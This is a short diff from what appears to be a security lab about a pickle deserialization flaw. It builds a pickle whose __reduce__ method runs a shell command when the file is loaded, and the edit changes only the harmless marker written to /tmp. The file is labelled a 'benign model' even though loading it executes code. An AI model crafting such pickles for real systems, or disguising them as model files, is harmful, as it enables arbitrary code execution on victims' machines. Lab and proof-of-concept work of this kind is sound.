@@ -203,7 +203,7 @@ python3 - <<'PY'
 import pickle, subprocess
 class Marker:
     def __reduce__(self):
-        return subprocess.check_output, (["/bin/sh", "-c", "printf NLTK-LAB-MARKER > /tmp/nltk-lab-marker"],)
+        return subprocess.check_output, (["/bin/sh", "-c", "printf NLTK-CVE-78683-OK > /tmp/nltk-cve-78683-lab-proof.txt"],)
 with open("lab06-benign-model.pkl", "wb") as stream:
     pickle.dump(Marker(), stream)
 PY
